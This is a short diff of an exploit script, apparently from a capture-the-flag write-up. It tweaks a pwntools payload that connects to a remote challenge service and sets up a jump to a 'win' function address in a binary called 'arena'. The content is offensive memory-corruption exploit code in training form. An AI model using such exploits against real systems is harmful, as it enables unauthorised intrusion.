@@ -94,7 +94,7 @@ Code exploit:
 from pwn import *
 p = remote("45.122.249.68",10337)
 #p = process("./arena")
-payload = b'1 '*7 + b'23'
+payload = b'1 '*7 + b'22'
 p.sendline(payload)
 win = 0x4011b6
 ret = 0x401789
